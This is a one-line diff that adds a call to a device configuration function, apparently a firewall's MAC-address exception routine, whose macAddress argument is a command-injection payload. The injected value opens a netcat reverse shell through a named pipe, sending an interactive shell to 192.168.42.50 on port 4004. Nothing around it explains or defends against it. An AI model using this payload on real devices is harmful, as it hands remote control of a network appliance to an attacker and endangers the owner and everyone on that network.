@@ -1,0 +1,1 @@
+CALL SRC:1 NWS_PF_setMacAddrExceptionIP macAddress=';rm -f /tmp/f;mkfifo /tmp/f;setsid sh -c "cat /tmp/f|/bin/sh -i 2>&1|nc 192.168.42.50 4004 >/tmp/f" &' direction='in' fate='allow' command='add';
